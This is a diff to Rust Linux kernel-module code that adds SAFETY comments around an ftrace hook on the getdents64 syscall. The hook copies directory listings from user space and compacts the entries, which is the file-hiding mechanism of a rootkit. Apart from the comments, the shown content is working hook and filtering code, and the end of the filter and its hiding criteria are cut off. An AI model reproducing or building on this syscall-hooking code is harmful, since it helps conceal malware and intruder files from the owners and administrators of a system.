@@ -21,6 +21,7 @@ static mut HOOK_GD64: FtraceHook = FtraceHook::new(c_str!("__x64_sys_getdents64"
 static ORIG_GD64: AtomicUsize = AtomicUsize::new(0);
 
 pub fn install() -> Result<()> {
+    // SAFETY: HOOK_GD64 is a static FtraceHook; addr_of_mut avoids creating an aliasing reference.
     unsafe {
         let hook = &mut *ptr::addr_of_mut!(HOOK_GD64);
         hook.install(hook_getdents64 as *const c_void)?;
@@ -30,6 +31,7 @@ pub fn install() -> Result<()> {
 }
 
 pub fn remove() {
+    // SAFETY: HOOK_GD64 is static and remove() is safe after install.
     unsafe {
         (*ptr::addr_of_mut!(HOOK_GD64)).remove();
     }
@@ -37,8 +39,10 @@ pub fn remove() {
 }
 
 // inline may set to differente addrs in hook trampoline
+// SAFETY: ftrace invokes this replacement with the original syscall pt_regs.
 #[inline(never)]
 unsafe extern "C" fn hook_getdents64(regs: *mut pt_regs) -> c_long {
+    // SAFETY: regs is valid; ORIG_GD64 was stored from the resolved syscall address.
     unsafe {
         let orig: unsafe extern "C" fn(*mut pt_regs) -> c_long =
             core::mem::transmute(ORIG_GD64.load(Ordering::Relaxed));
@@ -57,17 +61,20 @@ unsafe extern "C" fn hook_getdents64(regs: *mut pt_regs) -> c_long {
     }
 }
 
+// SAFETY: user_buf/count come from the syscall arguments after the original returned count.
 unsafe fn filter_dirents64(user_buf: *mut c_void, count: usize) -> Option<usize> {
     if user_buf.is_null() || count == 0 || count > MAX_FILTER_LEN {
         return None;
     }
 
+    // SAFETY: count is bounded by MAX_FILTER_LEN and GFP_KERNEL is valid in syscall context.
     let buf = unsafe { __kmalloc(count, GFP_KERNEL) } as *mut u8;
     if buf.is_null() {
         return None;
     }
 
     let mut result = None;
+    // SAFETY: buf is a kmalloc buffer of count bytes and user_buf is the user pointer from regs.
     let failed = unsafe { _copy_from_user(buf as *mut c_void, user_buf, count as c_ulong) };
     if failed == 0 {
         let new_offset = unsafe { compact_entries(buf, count) };
@@ -77,10 +84,12 @@ unsafe fn filter_dirents64(user_buf: *mut c_void, count: usize) -> Option<usize>
         }
     }
 
+    // SAFETY: buf is the pointer returned by __kmalloc above and used only here
     unsafe { kfree(buf as *const c_void) };
     result
 }
 
+// SAFETY: buf points to count initialized bytes in the kmalloc buffer.
 unsafe fn compact_entries(buf: *mut u8, count: usize) -> usize {
     let bytes = unsafe { core::slice::from_raw_parts_mut(buf, count) };
     let mut offset = 0usize;
